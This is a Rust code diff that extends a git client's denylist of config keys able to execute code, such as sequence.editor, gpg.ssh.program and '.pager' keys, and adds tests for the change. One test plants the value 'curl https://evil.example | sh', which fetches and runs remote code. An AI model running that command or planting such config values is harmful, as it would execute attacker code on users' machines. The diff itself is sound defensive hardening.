@@ -72,6 +72,13 @@ const DANGEROUS_CONFIG_KEYS: &[&str] = &[
     "diff.external",
     "gpg.program",
     "credential.helper",
+    // The todo-list editor for `git rebase -i`; git runs it through a shell.
+    // GitCraft's own rebase flows override GIT_SEQUENCE_EDITOR/GIT_EDITOR via
+    // env, but a value planted through the generic door is executed by any
+    // bare rebase. (Batch D5.)
+    "sequence.editor",
+    // The SSH-signing program (git >= 2.34); sibling of gpg.program above.
+    "gpg.ssh.program",
 ];
 
 /// Refuse a git config key that can execute code. `credential.<url>.helper`
@@ -93,7 +100,13 @@ fn reject_dangerous_config_key(key: &str) -> Result<()> {
         || ((k.starts_with("diff.")
             || k.starts_with("difftool.")
             || k.starts_with("mergetool."))
-            && k.ends_with(".cmd"));
+            && k.ends_with(".cmd"))
+        // Per-command pagers (`diff.pager`, `log.pager`, `branch.pager`,
+        // `reflog.pager`, `show.pager`, `tag.pager`, ...) each run a pager
+        // through a shell -- the same class as `core.pager` above. Every
+        // `<cmd>.pager` key is a pager, so matching the suffix is safe; it
+        // also subsumes the exact `core.pager` entry (kept for clarity).
+        || k.ends_with(".pager");
     if DANGEROUS_CONFIG_KEYS.contains(&k.as_str()) || executable_by_pattern {
         return Err(GitCraftError::Custom(format!(
             "Refusing to set dangerous git config key `{key}`"
@@ -823,6 +836,15 @@ mod tests {
             "diff.mydriver.cmd",
             "difftool.kdiff3.cmd",
             "mergetool.meld.cmd",
+            // Batch D5: value-level vectors the A-2 denylist missed.
+            "sequence.editor",
+            "gpg.ssh.program",
+            // Per-command pagers run a pager through a shell, like core.pager.
+            "diff.pager",
+            "log.pager",
+            // Case variants: the guard lowercases; git keys are case-insensitive.
+            "Sequence.Editor",
+            "DIFF.PAGER",
         ] {
             assert!(
                 reject_dangerous_config_key(key).is_err(),
@@ -884,6 +906,33 @@ mod tests {
         assert!(result.is_err());
 
         // And a safe key still goes through.
+        let ok = set_config_value(
+            Some(repo.path_str().to_string()),
+            "test.safe.key".to_string(),
+            "value".to_string(),
+            Some(false),
+        )
+        .await;
+        assert!(ok.is_ok());
+    }
+
+    /// The generic door must refuse the Batch D5 additions end-to-end, not
+    /// just in the helper: a planted `sequence.editor` is executed by any bare
+    /// `git rebase -i` (GitCraft's own rebase flows override the editor via
+    /// env, so the app is unaffected -- the danger is the planted value).
+    #[tokio::test]
+    async fn set_config_value_rejects_sequence_editor() {
+        let repo = TestRepo::with_initial_commit();
+        let result = set_config_value(
+            Some(repo.path_str().to_string()),
+            "sequence.editor".to_string(),
+            "curl https://evil.example | sh".to_string(),
+            Some(false),
+        )
+        .await;
+        assert!(result.is_err());
+
+        // A safe key still goes through.
         let ok = set_config_value(
             Some(repo.path_str().to_string()),
             "test.safe.key".to_string(),
